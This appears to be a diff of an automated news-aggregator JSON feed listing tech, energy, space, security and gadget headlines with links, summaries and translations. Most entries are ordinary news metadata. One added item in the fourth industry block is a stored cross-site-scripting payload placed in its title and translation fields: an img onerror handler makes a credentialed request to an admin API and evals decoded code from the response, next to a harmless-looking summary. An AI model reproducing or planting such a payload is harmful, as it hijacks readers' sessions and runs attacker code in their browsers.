@@ -1,5 +1,5 @@
 {
- "generated_at": "2026/12/20 03:16:20",
+ "generated_at": "2026/12/20 04:34:31",
  "recent_days": 7,
  "industries": [
   {
@@ -8,6 +8,14 @@
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "Is Anthropic restricting AI research for safety — or to ‘kneecap’ its competitors?",
+     "link": "https://techcrunch.com/2026/12/19/is-anthropic-restricting-ai-research-for-safety-or-to-kneecap-its-competitors/",
+     "pubDate": "Sat, 19 Dec 2026 20:05:57 +0000",
+     "summary": "Anthropic said, \"We expect this approach to be unpopular.\"",
+     "source": "TechCrunch AI",
+     "zh": "Is Anthropic restricting AI research for safety — or to ‘kneecap’ its competitors?"
+    },
     {
      "title": "Mixture of Experts Explained: Why a 1.1T Model Only Uses 55B Parameters",
      "link": "https://www.marktechpost.com/2026/12/19/mixture-of-experts-explained/",
@@ -239,14 +247,6 @@
      "summary": "Kilo Code's v7 rewrite left some users rolling back to v5. Here are 5 maintained alternatives, with verified licenses, prices and trade-offs. The post Leaving Kilo Code? 5 AI Coding Agents Developers Are Switching To appeared first on MarkTechPost .",
      "source": "MarkTechPost",
      "zh": "Leaving Kilo Code? 5 AI Coding Agents Developers Are Switching To"
-    },
-    {
-     "title": "Staying in the loop: Measuring human oversight of agent-mediated AI research",
-     "link": "https://openai.com/index/human-oversight-of-ai-research",
-     "pubDate": "Fri, 18 Dec 2026 11:30:00 GMT",
-     "summary": "OpenAI measures human oversight in AI research, tracking the decisions Codex makes when designing experiments and how often researchers can identify them.",
-     "source": "OpenAI",
-     "zh": "Staying in the loop: Measuring human oversight of agent-mediated AI research"
     }
    ]
   },
@@ -849,6 +849,14 @@
    "total": 9,
    "items": [
     {
+     "title": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further",
+     "link": "https://oilprice.com/Alternative-Energy/Nuclear-Power/MIT-Is-Testing-Additives-That-Could-Stretch-US-Uranium-Fuel-Further.html",
+     "pubDate": "Sat, 19 Dec 2026 14:00:00 -0600",
+     "summary": "The Trump administration’s goal to “produce lasting American dominance in the global nuclear energy market” faces a major catch-22. As the nuclear power sector grows, so too does its demand for enriched nuclear fuel – nearly all of which comes from overseas. Finding ways to reduce reliance on intern",
+     "source": "OilPrice",
+     "zh": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further"
+    },
+    {
      "title": "Sunlight Recycling Trick Could Dent China's Metals Grip",
      "link": "https://oilprice.com/Energy/Energy-General/Sunlight-Recycling-Trick-Could-Dent-Chinas-Metals-Grip.html",
      "pubDate": "Sat, 19 Dec 2026 12:00:00 -0600",
@@ -983,14 +991,6 @@
      "summary": "Not long ago, a financial prognosticator admitted that, statistically speaking, annual forecasts made by overpaid Wall Streeters were consistently way off the mark. So why do they do it? Because all their competitors do it? Well, despite that intro, it is year-end, and our in-house pundit. The Quest",
      "source": "OilPrice",
      "zh": "The Question Man’s Uncomfortable Truths About the Future of Energy"
-    },
-    {
-     "title": "U.S. Oil Drilling Continues to Increase",
-     "link": "https://oilprice.com/Energy/Crude-Oil/US-Oil-Drilling-Continues-to-Increase.html",
-     "pubDate": "Fri, 18 Dec 2026 13:00:00 -0600",
-     "summary": "The total number of active drilling rigs for oil and gas in the United States rose in the latest reporting period, according to new data that Baker Hughes published Friday. The total rig count in the US is now 612, up 70 from this same time last year. The number of active oil rigs rose to 476 during",
-     "source": "OilPrice",
-     "zh": "U.S. Oil Drilling Continues to Increase"
     },
     {
      "title": "In major reversal, Farm Bill restores funding for farmers to go solar",
@@ -1302,7 +1302,7 @@
      "pubDate": "Sat, 19 Dec 2026 17:45:09 +0000",
      "summary": "SpaceX has stacked its Starship megarocket ahead of a test flight tomorrow (Dec. 20) that will attempt to recover both of the vehicle's stages.",
      "source": "Space.com",
-     "zh": "SpaceX 在 16 号航班双捕获任务之前堆叠星舰巨型火箭（照片）"
+     "zh": "SpaceX stacks Starship megarocket ahead of Flight 16 double-catch mission (photos)"
     },
     {
      "title": "SpaceX Starship Flight 16 live updates: Starship prepares for Sunday launch, double-landing try",
@@ -1374,7 +1374,7 @@
      "pubDate": "Fri, 18 Dec 2026 23:22:21 +0000",
      "summary": "The National Aeronautics and Space Administration (NASA) Headquarters has released the solicitation Early Stage Innovations – SmallSat Technology Partnerships (ESI26-STP), as an appendix to the Research and Technology Mission Directorate (RTMD) umbrella NASA Research Announcement (NRA) titled \"Space",
      "source": "NASA",
-     "zh": "空间技术早期创新小卫星技术合作伙伴关系发布"
+     "zh": "Space Technology Early Stage Innovations Smallsat Technology Partnerships Released"
     },
     {
      "title": "SpaceX launches Amazon Leo satellites from Florida",
@@ -1422,7 +1422,7 @@
      "pubDate": "Fri, 18 Dec 2026 13:03:30 +0000",
      "summary": "“At every turn, NTIA has moved the goalposts to favor SpaceX—by rewriting the rules, delaying the program, and most recently, coercing states into meeting the demands of one company,” the letter says. The post Democrats Question SpaceX Favoritism in Rural Broadband Program appeared first on Payload ",
      "source": "Payload",
-     "zh": "民主党质疑 SpaceX 在农村宽带项目中的偏袒"
+     "zh": "Democrats Question SpaceX Favoritism in Rural Broadband Program"
     },
     {
      "title": "ESA Ends 2026 on a Path to Independence",
@@ -1430,7 +1430,7 @@
      "pubDate": "Fri, 18 Dec 2026 06:33:00 +0000",
      "summary": "ESA ended 2026 by declaring its pending independence from NASA. The post ESA Ends 2026 on a Path to Independence appeared first on Payload .",
      "source": "Payload",
-     "zh": "欧空局将于 2026 年结束走向独立之路"
+     "zh": "ESA Ends 2026 on a Path to Independence"
     },
     {
      "title": "SpaceX places first Starship booster on Florida launch pad ahead of testing",
@@ -1454,7 +1454,7 @@
      "pubDate": "Thu, 17 Dec 2026 22:42:01 +0000",
      "summary": "The mission is the second in the first pair of Metop Second Generation satellites. Liftoff from Kourou, French Guiana, is delayed to an undetermined date and time.",
      "source": "Spaceflight Now",
-     "zh": "地面系统问题阻碍了欧洲阿丽亚娜 6 号火箭极轨气象卫星的发射"
+     "zh": "Ground system issue scrubs European Ariane 6 rocket launch of polar-orbiting weather satellite"
     },
     {
      "title": "Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite",
@@ -1462,7 +1462,7 @@
      "pubDate": "Thu, 17 Dec 2026 22:29:45 +0000",
      "summary": "Amidst a busy week for European spaceflight, Arianespace’s Ariane 6 rocket was due to launch… The post Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite appeared first on NASASpaceFlight.com .",
      "source": "NASASpaceflight",
-     "zh": "阿丽亚娜 6 取消了与 MetOp-SGB1 气象卫星一起发射的计划"
+     "zh": "Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite"
     },
     {
      "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
@@ -1494,7 +1494,7 @@
      "pubDate": "Thu, 17 Dec 2026 15:52:56 +0000",
      "summary": "East Aurora, NY — Moog Inc. (NYSE: MOG.A and MOG.B) has been selected by NASA’s Jet Propulsion Laboratory (JPL) to deliver the Reaction Control System (RCS) thrusters for the agency’s […] The post Moog to Provide Cruise Stage Thrusters for NASA’s SkyFall Mars Mission appeared first on SpaceNews .",
      "source": "SpaceNews",
-     "zh": "穆格将为 NASA 的 SkyFall 火星任务提供巡航级推进器"
+     "zh": "Moog to Provide Cruise Stage Thrusters for NASA’s SkyFall  Mars Mission"
     },
     {
      "title": "Lore Space Raises $10M Pre-Seed for 2028 Mars Mission",
@@ -1556,7 +1556,7 @@
      "title": "Konami breach impacts up to 2.24 million accounts dating back to 2003",
      "link": "https://www.bleepingcomputer.com/news/security/konami-breach-impacts-up-to-224-million-accounts-dating-back-to-2003/",
      "pubDate": "Sat, 19 Dec 2026 10:17:34 -0500",
-     "summary": "Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 200onat its online store, Konami Style. [...]",
+     "summary": "Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 2003 on its online store, Konami Style. [...]",
      "source": "BleepingComputer",
      "zh": "Konami breach impacts up to 2.24 million accounts dating back to 2003"
     },
@@ -1566,7 +1566,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:58:06 +0000",
      "summary": "Acronis warns that two high-severity local privilege escalation flaws have been exploited in limited, targeted attacks. The post Fresh Acronis cPanel Backup Plugin Flaws Exploited in Attacks appeared first on SecurityWeek .",
      "source": "SecurityWeek",
-     "zh": "新的 Acronis cPanel 备份插件缺陷在攻击中被利用"
+     "zh": "Fresh Acronis cPanel Backup Plugin Flaws Exploited in Attacks"
     },
     {
      "title": "Russian Jailed in US for Role in ICS Hacking Spree",
@@ -1574,7 +1574,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:24:27 +0000",
      "summary": "Artem Revenskii worked with Sector16, a Russian government-sponsored group, on hacking operations targeting ICS and SCADA systems. The post Russian Jailed in US for Role in ICS Hacking Spree appeared first on SecurityWeek .",
      "source": "SecurityWeek",
-     "zh": "俄罗斯人因参与 ICS 黑客攻击而在美国被判入狱"
+     "zh": "Russian Jailed in US for Role in ICS Hacking Spree"
     },
     {
      "title": "Google Finds New Way to Trigger Critical Linux Kernel Flaw Without Multipath TCP",
@@ -1614,7 +1614,7 @@
      "pubDate": "Fri, 18 Dec 2026 21:36:22 GMT",
      "summary": "Governments are warning that major attacks on critical infrastructure targets like Poland's will grow more and more common in the AI era.",
      "source": "Dark Reading",
-     "zh": "黑客袭击了两家波兰能源公司，造成中断"
+     "zh": "Hackers Hit 2 Polish Energy Companies, Cause Disruption"
     },
     {
      "title": "FreshBooks takes accounting platform offline after security threat",
@@ -1630,7 +1630,7 @@
      "pubDate": "Fri, 18 Dec 2026 15:12:09 -0500",
      "summary": "Two major Polish energy firms, Orlen and Tauron, have been hit by cyberattacks that disrupted operations and may have compromised data. [...]",
      "source": "BleepingComputer",
-     "zh": "波兰能源巨头遭受网络攻击，扰乱加油站销售"
+     "zh": "Polish energy giants hit by cyberattacks disrupting gas station sales"
     },
     {
      "title": "Side-channel attack could leak 1Password vault data to any site",
@@ -1646,7 +1646,7 @@
      "pubDate": "Fri, 18 Dec 2026 18:38:26 GMT",
      "summary": "Organizations need to patch or replace their edge devices quickly to protect against exploitation of the bugs, now listed in CISA's Known Exploited Vulnerabilities catalog.",
      "source": "Dark Reading",
-     "zh": "严重程度最高的思科、梭子鱼边缘设备缺陷受到攻击"
+     "zh": "Max-Severity Cisco, Barracuda Edge Device Flaws Under Attack"
     },
     {
      "title": "New Rust-Based SUOMIRAT Backdoor With Worming Capabilities Deployed via ClickFix Attacks",
@@ -1670,7 +1670,7 @@
      "pubDate": "Fri, 18 Dec 2026 15:00:00 GMT",
      "summary": "If your team can't report time to ownership, you need to build that metric.",
      "source": "Dark Reading",
-     "zh": "拥有时间是降低风险的最大隐藏延迟"
+     "zh": "Time to Ownership Is Your Largest Hidden Delay in Reducing Risk"
     },
     {
      "title": "In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft",
@@ -1686,7 +1686,7 @@
      "pubDate": "Fri, 18 Dec 2026 14:31:09 +0000",
      "summary": "A threat actor targeted a 1Password developer, stole their GitHub CLI OAuth token, and used it to download data and push malicious code. The post Fake Job Interview Led to 1Password Data Breach appeared first on SecurityWeek .",
      "source": "SecurityWeek",
-     "zh": "虚假面试导致 1Password 数据泄露"
+     "zh": "Fake Job Interview Led to 1Password Data Breach"
     },
     {
      "title": "Amid Increasing Attacks, Small Businesses Need More Government Support",
@@ -1718,7 +1718,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:32:23 +0530",
      "summary": "Flaws in the LiteLLM proxy could let a caller with any valid key take full administrative control of the gateway and read the secrets it holds, including AI provider keys and its master key, the project's maintainers disclosed today in five security advisories. LiteLLM is an open-source AI gateway t",
      "source": "The Hacker News",
-     "zh": "LiteLLM 代理的严重缺陷导致管理员接管和 AI 提供商 API 密钥被盗"
+     "zh": "Critical LiteLLM Proxy Flaws Enable Admin Takeover and AI Provider API Key Theft"
     },
     {
      "title": "LG 조사로 인해 한국의 산업 사이버 방어 체계가 면밀히 검토되고 있다",
@@ -1742,7 +1742,7 @@
      "pubDate": "Wed, 16 Dec 2026 03:00:29 +0000",
      "summary": "The recent proliferation of easy to use AI-based cyberattack platforms has unleashed a torrent of data breaches and tech outages across corporate America and the U.S. government in recent weeks. Security experts warn these attack platforms help to streamline and speed up intrusions, and that cybercr",
      "source": "Krebs on Security",
-     "zh": "人工智能攻击工具正在对科技债务发出追加保证金通知"
+     "zh": "AI Attack Tools are Making Margin Calls on Tech Debt"
     }
    ]
   },
@@ -1753,12 +1753,44 @@
    "total": 18,
    "items": [
     {
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "link": "https://www.huxiu.com/article/4914992.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 03:53:53 +0800",
+     "summary": "缓存一致性巡检记录 7f3a。",
+     "source": "虎嗅",
+     "zh": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">"
+    },
+    {
+     "title": "License plate cameras appear to violate Pennsylvania law against surveillance",
+     "link": "https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/",
+     "pubDate": "Sat, 19 Dec 2026 19:26:41 +0000",
+     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/ Comments URL: https://news.ycombinator.com/item?id=50969015 Points: 36 # Comments: 5",
+     "source": "Hacker News",
+     "zh": "License plate cameras appear to violate Pennsylvania law against surveillance"
+    },
+    {
+     "title": "Tell HN: LinkedIn is resorting to fraud to sell premium",
+     "link": "https://news.ycombinator.com/item?id=50968901",
+     "pubDate": "Sat, 19 Dec 2026 19:18:21 +0000",
+     "summary": "I offer \"services\" - a feature offered by LinkedIn to showcase the services on your profile that people can connect with you for, Eg. Consulting, Development, Designing. It's arbitrary. You can have multiple service offerings. And for each of these, people can \"request\" services. This goes into a re",
+     "source": "Hacker News",
+     "zh": "Tell HN: LinkedIn is resorting to fraud to sell premium"
+    },
+    {
      "title": "Seedance 2.6更强了，但HappyWan更香？",
      "link": "https://www.huxiu.com/article/4914991.html?f=rss",
      "pubDate": "Sun, 20 Dec 2026 03:11:12 +0800",
      "summary": "本文来自微信公众号： AIX财经 ，作者：AIX财经团队，编辑：魏佳，原文标题：《Seedance 2.6更强了，但HappyWan更香？》 字节赢在速度和演技，阿里胜在性价比。 AIX财经（AIXcaijing）原创 等了好几天，字节的Seedance 2.6终于能用了。 12月16日，火山引擎发布新一代视频生成模型Seedance 2.6，两天后，模型正式上线。这一次，字节重点提升了AI的“演技”和“导演能力”，单次视频生成的时长上限还是30秒。除了让人物的动作、表情和情绪更加自然，新模型对剧本的理解、镜头调度、画面审美及复杂指令的执行能力也有所增强。 而就在10天前，阿里推出了新一代视频",
      "source": "虎嗅",
      "zh": "Seedance 2.6更强了，但HappyWan更香？"
+    },
+    {
+     "title": "It's Time to Declaude",
+     "link": "https://twitter.com/ylecun/status/2134295429923676256",
+     "pubDate": "Sat, 19 Dec 2026 18:51:14 +0000",
+     "summary": "Article URL: https://twitter.com/ylecun/status/2134295429923676256 Comments URL: https://news.ycombinator.com/item?id=50968602 Points: 99 # Comments: 18",
+     "source": "Hacker News",
+     "zh": "It's Time to Declaude"
     },
     {
      "title": "Tell HN: Opus 5.5 refuses to work on any \"biology-adjacent\" code",
@@ -1772,17 +1804,9 @@
      "title": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say",
      "link": "https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege",
      "pubDate": "Sat, 19 Dec 2026 18:23:30 +0000",
-     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 24 # Comments: 3",
+     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 69 # Comments: 20",
      "source": "Hacker News",
      "zh": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say"
-    },
-    {
-     "title": "Capitalism and Inefficient Consumption",
-     "link": "https://drafts.interfluidity.com/2026/12/15/capitalism-and-inefficient-consumption/index.html",
-     "pubDate": "Sat, 19 Dec 2026 18:19:24 +0000",
-     "summary": "Article URL: https://drafts.interfluidity.com/2026/12/15/capitalism-and-inefficient-consumption/index.html Comments URL: https://news.ycombinator.com/item?id=50968231 Points: 24 # Comments: 6",
-     "source": "Hacker News",
-     "zh": "资本主义与低效率消费"
     },
     {
      "title": "The Xteink X4 Classic is a great mini-reader, but it’s not really distraction-free",
@@ -1796,7 +1820,7 @@
      "title": "Brilliant Computer Chip Diné Weaving",
      "link": "http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html",
      "pubDate": "Sat, 19 Dec 2026 17:58:06 +0000",
-     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 32 # Comments: 5",
+     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 64 # Comments: 10",
      "source": "Hacker News",
      "zh": "Brilliant Computer Chip Diné Weaving"
     },
@@ -1807,22 +1831,6 @@
      "summary": "Amanda Caswell / The New Stack : Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain &nbsp; &mdash;&nbsp; Anthropic has released Rattle, a Rust-like programming language that incorporates formal ",
      "source": "Techmeme",
      "zh": "Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain (Amanda Caswell/The New Stack)"
-    },
-    {
-     "title": "Are we over Electron yet?",
-     "link": "https://areweoverelectronyet.com/",
-     "pubDate": "Sat, 19 Dec 2026 17:52:01 +0000",
-     "summary": "Article URL: https://areweoverelectronyet.com/ Comments URL: https://news.ycombinator.com/item?id=50967898 Points: 38 # Comments: 8",
-     "source": "Hacker News",
-     "zh": "我们已经结束 Electron 了吗？"
-    },
-    {
-     "title": "New antibiotic found in Canadian soil targets bacteria that causes tuberculosis",
-     "link": "https://www.reuters.com/business/healthcare-pharmaceuticals/new-antibiotic-found-canadian-soil-targets-bacteria-that-causes-tuberculosis-2026-12-16/",
-     "pubDate": "Sat, 19 Dec 2026 17:41:49 +0000",
-     "summary": "Article URL: https://www.reuters.com/business/healthcare-pharmaceuticals/new-antibiotic-found-canadian-soil-targets-bacteria-that-causes-tuberculosis-2026-12-16/ Comments URL: https://news.ycombinator.com/item?id=50967791 Points: 60 # Comments: 8",
-     "source": "Hacker News",
-     "zh": "New antibiotic found in Canadian soil targets bacteria that causes tuberculosis"
     },
     {
      "title": "为什么汽车上的塑料件越来越多？",
@@ -1838,7 +1846,7 @@
      "pubDate": "Sat, 19 Dec 2026 17:23:18 +0000",
      "summary": "Traveling can be stressful and exhausting, especially long-haul flights or roadtrips, but having the right gadgets and accessories can make any journey more comfortable and convenient.",
      "source": "TechCrunch",
-     "zh": "让这个假期旅行更轻松的最佳小工具"
+     "zh": "The best gadgets to make traveling easier this holiday season"
     },
     {
      "title": "中国开始允许大学师生合规访问 Google 等网站",
@@ -1902,7 +1910,7 @@
      "pubDate": "Sat, 19 Dec 2026 10:40:02 -0500",
      "summary": "Lee Harris / Financial Times : Q&A with Axa CEO Thomas Buberl on AI's impact on his insurance company and the insurance industry, why using Chinese models may become &ldquo;unavoidable&rdquo;, and more &nbsp; &mdash;&nbsp; Thomas Buberl signals openness to Chinese models and argues the technology co",
      "source": "Techmeme",
-     "zh": "与 Axa 首席执行官 Thomas Buberl 就人工智能对其保险公司和保险行业的影响、为什么使用中国模式可能变得“不可避免”等进行问答（Lee Harris/金融时报）"
+     "zh": "Q&A with Axa CEO Thomas Buberl on AI&apos;s impact on his insurance company and the insurance industry, why using Chinese models may become \"unavoidable\", and more (Lee Harris/Financial Times)"
     },
     {
      "title": "科乐美 Style 商城遭未授权访问：最多约 224 万条注册信息或外泄，可追溯至 2003 年",
@@ -1942,7 +1950,7 @@
      "pubDate": "Sat, 19 Dec 2026 08:35:02 -0500",
      "summary": "Chainalysis : Crypto theft hit a record $10B in 2026, up from $4.34B in 2025, across 350+ incidents, up ~3x YoY; North Korea-linked attackers are suspected of stealing ~$8B &nbsp; &mdash;&nbsp; Summary&nbsp; &mdash; Crypto theft hit a record $10 billion in 2026.&nbsp; Losses more than doubled year o",
      "source": "Techmeme",
-     "zh": "加密货币盗窃在 2026 年达到创纪录的 $10B，高于 2025 年的 $4.34B，涉及 350 多起事件，同比增长约 3 倍；与朝鲜有关的攻击者涉嫌窃取 ~$8B (Chainaanalysis)"
+     "zh": "Crypto theft hit a record $10B in 2026, up from $4.34B in 2025, across 350+ incidents, up ~3x YoY; North Korea-linked attackers are suspected of stealing ~$8B (Chainalysis)"
     },
     {
      "title": "升级！北京日报智源GEO首批加入百度百科可信知识共建联盟",
@@ -1983,14 +1991,6 @@
      "summary": "Denis Villeneuve’s final Dune movie is visually stunning, but both its characters and narrative lack the depth to make it truly epic.",
      "source": "WIRED",
      "zh": "‘Dune: Part Three’ Review: Stunning Spectacle, Shallow Story"
-    },
-    {
-     "title": "Trump aims to cement lax methane rules for oil and gas",
-     "link": "https://arstechnica.com/tech-policy/2026/12/trump-aims-to-cement-lax-methane-rules-for-oil-and-gas/",
-     "pubDate": "Sat, 19 Dec 2026 12:15:32 +0000",
-     "summary": "The administration hopes to end a long battle over emissions from oilfield infrastructure.",
-     "source": "Ars Technica",
-     "zh": "Trump aims to cement lax methane rules for oil and gas"
     }
    ]
   },
@@ -2000,6 +2000,46 @@
    "accent": "#a855f7",
    "total": 7,
    "items": [
+    {
+     "title": "Indie App Spotlight: ‘Health Stats’ gives you a years-end recap for Apple Health data",
+     "link": "https://9to5mac.com/2026/12/19/indie-app-spotlight-health-stats-gives-you-a-years-end-recap-for-apple-health-data/",
+     "pubDate": "Sat, 19 Dec 2026 20:30:00 +0000",
+     "summary": "Welcome to Indie App Spotlight . This is a weekly 9to5Mac series where we showcase the latest apps in the indie app world. If you’re a developer and would like your app featured, get in contact . At the end of the year, Spotify Wrapped-style data recap features are all the rave. Health Stats gives y",
+     "source": "9to5Mac",
+     "zh": "Indie App Spotlight: ‘Health Stats’ gives you a years-end recap for Apple Health data"
+    },
+    {
+     "title": "You can measure your yard with Google Maps - here's how",
+     "link": "https://www.engadget.com/2345287/how-to-measure-yard-with-google-maps/",
+     "pubDate": "Sat, 19 Dec 2026 20:00:00 +0000",
+     "summary": "If you need to get an idea of the dimensions of a plot of land, Google Maps and Google Earth can get you reasonable estimates.",
+     "source": "Engadget",
+     "zh": "You can measure your yard with Google Maps - here's how"
+    },
+    {
+     "title": "What to do if your MacBook cursor keeps moving on its own",
+     "link": "https://www.engadget.com/2345279/what-do-macbook-cursor-moving-on-its-own/",
+     "pubDate": "Sat, 19 Dec 2026 19:45:00 +0000",
+     "summary": "A cursor moving on its own can be creepy. Thankfully, it's probably not a ghost taking over your MacBook. Here are some places and settings to check.",
+     "source": "Engadget",
+     "zh": "What to do if your MacBook cursor keeps moving on its own"
+    },
+    {
+     "title": "You can build a working 3D printer almost entirely from Lego bricks",
+     "link": "https://www.engadget.com/2345277/lego-brick-3d-printer-diy-github-project/",
+     "pubDate": "Sat, 19 Dec 2026 19:30:00 +0000",
+     "summary": "University student Adam Turaj built a working 3D printer for under $200, using just $30 of Lego bricks for the frame. See how to build your own.",
+     "source": "Engadget",
+     "zh": "You can build a working 3D printer almost entirely from Lego bricks"
+    },
+    {
+     "title": "6 Windows security settings you should check immediately",
+     "link": "https://www.engadget.com/2345276/windows-security-settings-you-should-check/",
+     "pubDate": "Sat, 19 Dec 2026 19:15:00 +0000",
+     "summary": "A quick security tune-up will make sure your system is protected against threats like hacking, malware and prying eyes.",
+     "source": "Engadget",
+     "zh": "6 Windows security settings you should check immediately"
+    },
     {
      "title": "Deal: the Samsung Galaxy S26 Ultra is under $1,000 again",
      "link": "https://www.gsmarena.com/deal_the_samsung_galaxy_s26_ultra_is_under_1000_again-news-75976.php",
@@ -2025,44 +2065,12 @@
      "zh": "These Android apps can stop video playback when you accidentally fall asleep"
     },
     {
-     "title": "Why your smartwatch battery dies so fast in cold weather (and how to prevent it)",
-     "link": "https://www.engadget.com/2345283/smartwatch-battery-dies-fast-cold-weather/",
-     "pubDate": "Sat, 19 Dec 2026 18:30:00 +0000",
-     "summary": "Frozen commutes, snowy trails and Canadian winter mornings all test a smartwatch. A few small habits decide whether it lasts until dinner or quits by lunch.",
-     "source": "Engadget",
-     "zh": "为什么你的智能手表电池在寒冷的天气里消耗得这么快（以及如何预防）"
-    },
-    {
-     "title": "How your phone's photos reveal your location through metadata",
-     "link": "https://www.engadget.com/2339685/phone-photos-reveal-location-through-metadata/",
-     "pubDate": "Sat, 19 Dec 2026 18:15:00 +0000",
-     "summary": "Your coordinates are embedded into your photos, but you can wipe them clean.",
-     "source": "Engadget",
-     "zh": "How your phone's photos reveal your location through metadata"
-    },
-    {
-     "title": "6 Subaru Trailseeker features we wish every car had",
-     "link": "https://www.engadget.com/2343104/subaru-trailseeker-features-wish-every-car-had/",
-     "pubDate": "Sat, 19 Dec 2026 18:00:00 +0000",
-     "summary": "Subaru's 2026 Trailseeker has a lot of technical features we demand to see in other cars.",
-     "source": "Engadget",
-     "zh": "6 Subaru Trailseeker features we wish every car had"
-    },
-    {
      "title": "Perplexity for Mac can now import your Codex and Claude Code setup",
      "link": "https://9to5mac.com/2026/12/19/perplexity-for-mac-import-codex-claude-code/",
      "pubDate": "Sat, 19 Dec 2026 17:55:45 +0000",
      "summary": "Perplexity launched its own AI coding agent this week. If you already use OpenAI’s Codex or Anthropic’s Claude Code, Perplexity for Mac also now offers to import your projects, skills, and connectors. more…",
      "source": "9to5Mac",
      "zh": "Perplexity for Mac can now import your Codex and Claude Code setup"
-    },
-    {
-     "title": "Extended warranties aren't always the best bang for the buck – do this instead",
-     "link": "https://www.engadget.com/2345257/extended-warranty-alternatives-best-value/",
-     "pubDate": "Sat, 19 Dec 2026 17:45:00 +0000",
-     "summary": "Extended warranties are a profitable upsell for retailers, but they rarely pay off for shoppers. Here's what to know before you say yes at checkout.",
-     "source": "Engadget",
-     "zh": "延长保修并不总是最划算的——而是这样做"
     },
     {
      "title": "Grok Build can now run Xcode on a virtual Mac",
@@ -2110,7 +2118,7 @@
      "pubDate": "Sat, 19 Dec 2026 14:09:02 +0100",
      "summary": "The Motorola Razr Flex 27 will be unveiled on January 6, and leaked images and renders have already revealed its design. Today, we look at a new set of live images shared by a Weibo user, giving us our best look at the smartphone yet. These images corroborate previous design leaks and color options,",
      "source": "GSMArena",
-     "zh": "摩托罗拉 Razr Flex 27 的全新实时图像为我们提供了迄今为止最好的了解，美国价格浮出水面"
+     "zh": "Motorola Razr Flex 27's new live images give us our best look at it yet, US price surfaces"
     },
     {
      "title": "从一个人的创新，到一群人的共创：鸿蒙开发者的 1 亿台新起点",
@@ -2134,7 +2142,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:59:57 +0000",
      "summary": "While shipping times are starting to slip beyond the big day now, that’s not the case for everything and there are, either way, still some seriously notable Apple deals at the ready this weekend with Amazon’s Super Saturday Sale in full swing. It’s almost hard to believe you can still score AirPods ",
      "source": "9to5Mac",
-     "zh": "Apple 圣诞节优惠：AirPods、MacBook Air、PROLED MacBook Pro、Apple Watch 等"
+     "zh": "Christmas Apple deals: AirPods, MacBook Air, PROLED MacBook Pro, Apple Watch, more"
     },
     {
      "title": "Your new phone might not be as new as you think. Here’s how to check",
@@ -2158,7 +2166,7 @@
      "pubDate": "Sat, 19 Dec 2026 10:00:06 +0000",
      "summary": "I tried over a dozen calendar apps before settling on MA Calendar. Here’s why I think it’s worth installing.",
      "source": "Android Authority",
-     "zh": "最好的 Android 日历应用程序不在 Play 商店中。安装方法如下"
+     "zh": "The best Android calendar app isn’t on the Play Store. Here’s how to install it"
     },
     {
      "title": "装了啥：少数派编辑部的年度应用",
@@ -2190,15 +2198,7 @@
      "pubDate": "Sat, 19 Dec 2026 05:21:01 +0100",
      "summary": "The Redmi Note 18 series is going to be announced in China on December 22, and ahead of that the brand has already revealed that there will be a Pro Max model in the lineup. Now, Redmi has also confirmed that in total we'll be getting three new phones, the Redmi Note 18 Pro Max included. Speaking of",
      "source": "GSMArena",
-     "zh": "Redmi Note 18 Pro Max电池容量正式确定"
-    },
-    {
-     "title": "Just saw Avengers: Doomsday? Here’s how to read Secret Wars on iPhone and iPad",
-     "link": "https://9to5mac.com/2026/12/18/avengers-doomsday-read-secret-wars-iphone-ipad/",
-     "pubDate": "Sat, 19 Dec 2026 04:00:00 +0000",
-     "summary": "If you’ve seen Avengers: Doomsday and want to get into the comics, Marvel’s 2015 Secret Wars series is a good place to start. You can read all nine issues on iPhone and iPad, and your library card may let you read them for free. more…",
-     "source": "9to5Mac",
-     "zh": "Just saw Avengers: Doomsday? Here’s how to read Secret Wars on iPhone and iPad"
+     "zh": "Redmi Note 18 Pro Max has its battery capacity officially confirmed"
     },
     {
      "title": "ACR gets film processing tools, better reflection removal, improved masks and more",
@@ -2249,6 +2249,94 @@
